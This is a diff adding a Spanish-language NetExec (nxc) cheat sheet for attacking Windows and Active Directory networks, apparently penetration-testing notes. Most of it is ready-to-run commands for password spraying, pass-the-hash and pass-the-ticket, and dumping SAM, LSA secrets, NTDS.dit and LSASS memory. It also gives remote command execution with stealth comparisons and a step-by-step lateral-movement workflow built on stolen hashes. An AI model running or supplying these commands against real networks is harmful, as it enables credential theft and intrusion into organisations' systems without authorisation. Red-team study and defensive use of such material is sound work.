@@ -1,0 +1,158 @@
+
+================================================================================
+NETEXEC (nxc) CHEATSHEET — SMB / WMI / WINRM / DCOM
+================================================================================
+
+# nxc es el sucesor de CrackMapExec (mismo autor, sintaxis casi identica)
+# No es un unico protocolo: SMB y WinRM son protocolos propios de nxc.
+# WMI y DCOM NO son protocolos aparte: son METODOS DE EJECUCION dentro de SMB
+# (wmiexec usa DCOM como transporte para invocar WMI y lanzar el proceso).
+
+--------------------------------------------------------------------------------
+INSTALACION (si no viene en el sistema)
+--------------------------------------------------------------------------------
+pip install .              # dentro del repo clonado, dentro del venv
+pip install -e .           # modo editable
+# Requiere Rust si falla el build de 'aardwolf' (dependencia RDP):
+#   sudo apt install rustc cargo
+
+================================================================================
+SINTAXIS BASE
+================================================================================
+nxc <protocolo> <IP/rango/archivo> -u <user> -p '<pass>'
+
+# <protocolo> = smb | winrm | ldap | mssql | ssh | ftp | rdp | vnc | nfs
+# <IP/rango/archivo> acepta: IP unica, CIDR, o -iL <archivo_targets.txt>
+
+--------------------------------------------------------------------------------
+FORMAS DE AUTENTICACION
+--------------------------------------------------------------------------------
+-u <user>  -p '<pass>'         # usuario + contraseña
+-u <user>  -H <NTLM>           # pass-the-hash (formato :NTLM o LM:NTLM)
+-u <user>  -H <LM>:<NTLM>      # hash completo
+-k --use-kcache                # pass-the-ticket (usa KRB5CCNAME del entorno)
+-u <users.txt> -p <pass.txt>   # spraying / prueba en bloque
+--local-auth                   # autentica contra cuenta LOCAL, no de dominio
+-d <dominio>                   # especifica dominio si no va en el user
+
+================================================================================
+PROTOCOLO SMB
+================================================================================
+
+--------------------------------------------------------------------------------
+VALIDACION DE CREDENCIALES (comprobar acceso sin ejecutar nada)
+--------------------------------------------------------------------------------
+nxc smb <IP> -u <user> -p '<pass>'
+nxc smb <IP> -u <user> -H <NTLM>
+nxc smb <rango>/24 -u <user> -p '<pass>'          # barrido de red completo
+
+# Salida clave:
+#   [+] dominio\user:pass                  → credencial valida
+#   [+] dominio\user:pass (Pwn3d!)         → ademas es ADMIN LOCAL
+
+--------------------------------------------------------------------------------
+RECONOCIMIENTO (una vez validado el acceso)
+--------------------------------------------------------------------------------
+nxc smb <IP> -u <user> -p '<pass>' --shares            # listar shares
+nxc smb <IP> -u <user> -p '<pass>' --sessions           # sesiones activas
+nxc smb <IP> -u <user> -p '<pass>' --loggedon-users     # usuarios logueados
+nxc smb <IP> -u <user> -p '<pass>' --users               # usuarios del dominio
+nxc smb <IP> -u <user> -p '<pass>' --groups               # grupos del dominio
+nxc smb <IP> -u <user> -p '<pass>' --pass-pol             # politica de contraseñas
+nxc smb <IP> -u <user> -p '<pass>' -M spider_plus          # busca ficheros en shares
+
+--------------------------------------------------------------------------------
+DUMP DE CREDENCIALES (necesita admin local/dominio)
+--------------------------------------------------------------------------------
+nxc smb <IP> -u <user> -p '<pass>' --sam                # SAM local
+nxc smb <IP> -u <user> -p '<pass>' --lsa                # secretos LSA
+nxc smb <IP_DC> -u <user> -p '<pass>' --ntds             # NTDS.dit (DCSync, admin DC)
+
+--------------------------------------------------------------------------------
+EJECUCION REMOTA DE COMANDOS
+--------------------------------------------------------------------------------
+nxc smb <IP> -u <user> -p '<pass>' -x '<comando_cmd>'
+nxc smb <IP> -u <user> -p '<pass>' -X '<comando_powershell>'
+
+# --exec-method fuerza el metodo de ejecucion (por defecto prueba en orden):
+nxc smb <IP> -u <user> -p '<pass>' -x whoami --exec-method wmiexec
+nxc smb <IP> -u <user> -p '<pass>' -x whoami --exec-method atexec
+nxc smb <IP> -u <user> -p '<pass>' -x whoami --exec-method smbexec
+nxc smb <IP> -u <user> -p '<pass>' -x whoami --exec-method mmcexec
+
+--------------------------------------------------------------------------------
+COMPARATIVA METODOS DE EJECUCION (--exec-method)
+--------------------------------------------------------------------------------
+                    WMIEXEC              SMBEXEC              ATEXEC
+Transporte          DCOM (WMI)           SMB (named pipe)     RPC (Task Scheduler)
+Toca disco          NO                   SI (crea servicio)   SI (crea tarea programada)
+Sigilo              Alto                 Bajo (svc en log)    Medio (tarea en log)
+Interactivo         Semi (por comando)   Semi (por comando)   NO (solo salida final)
+Requisito           Puerto 135 + DCOM    Puerto 445           Puerto 135 (RPC)
+
+================================================================================
+PASS-THE-HASH Y PASS-THE-TICKET
+================================================================================
+# Formato hash: -H <NTLM> o -H <LM>:<NTLM>
+# LM vacio siempre = aad3b435b51404eeaad3b435b51404ee
+
+nxc smb <IP> -u <user> -H <NTLM>
+nxc smb <IP> -u <user> -H <NTLM> -x whoami
+
+# Pass-the-ticket (Kerberos, requiere ticket ya cargado)
+export KRB5CCNAME=<ticket>.ccache
+nxc smb <FQDN> -k --use-kcache -u <user>
+
+================================================================================
+PASSWORD SPRAYING
+================================================================================
+# 1 password contra muchos usuarios (evita lockout: 1 intento por usuario)
+nxc smb <IP> -u users.txt -p '<pass_unica>' --continue-on-success
+
+# Muchos usuarios contra muchas passwords (cuidado con lockout policy)
+nxc smb <IP> -u users.txt -p passwords.txt --continue-on-success
+
+# Comprobar politica de bloqueo ANTES de spray
+nxc smb <IP> -u <user> -p '<pass>' --pass-pol
+
+================================================================================
+PROTOCOLO WINRM
+================================================================================
+# Requiere que el usuario este en el grupo "Remote Management Users"
+# (no hace falta ser admin local, a diferencia de SMB exec)
+
+nxc winrm <IP> -u <user> -p '<pass>'                    # validar acceso
+nxc winrm <IP> -u <user> -H <NTLM>                      # pass-the-hash
+nxc winrm <IP> -u <user> -p '<pass>' -x '<comando>'     # ejecutar comando
+
+# Salida clave:
+#   [+] dominio\user:pass (Pwn3d!)   → ejecucion de comandos confirmada
+
+================================================================================
+MODULOS UTILES (-M / --module)
+================================================================================
+nxc smb <IP> -u <user> -p '<pass>' -M spider_plus       # localizar ficheros interesantes
+nxc smb <IP> -u <user> -p '<pass>' -M lsassy             # dump LSASS remoto (creds en memoria)
+nxc smb <IP> -u <user> -p '<pass>' -M nanodump            # dump minidump LSASS mas sigiloso
+nxc smb <IP> -u <user> -p '<pass>' -L                     # listar todos los modulos disponibles
+nxc smb <IP> -u <user> -p '<pass>' -M <modulo> --options   # ver opciones de un modulo
+
+================================================================================
+FLUJO TIPICO DE MOVIMIENTO LATERAL CON NXC
+================================================================================
+# 1. Validar credenciales obtenidas en un host contra toda la red
+nxc smb <rango>/24 -u <user> -H <NTLM>
+
+# 2. Filtrar los que dan "Pwn3d!" (admin local) → candidatos a saltar
+nxc smb <rango>/24 -u <user> -H <NTLM> --local-auth
+
+# 3. Reconocimiento rapido en los objetivos validos
+nxc smb <IP_objetivo> -u <user> -H <NTLM> --shares --sessions --loggedon-users
+
+# 4. Dump de credenciales para pivotar mas
+nxc smb <IP_objetivo> -u <user> -H <NTLM> --sam --lsa
+
+# 5. Ejecucion / shell en el objetivo final
+nxc smb <IP_objetivo> -u <user> -H <NTLM> -x whoami --exec-method wmiexec
+
+================================================================================
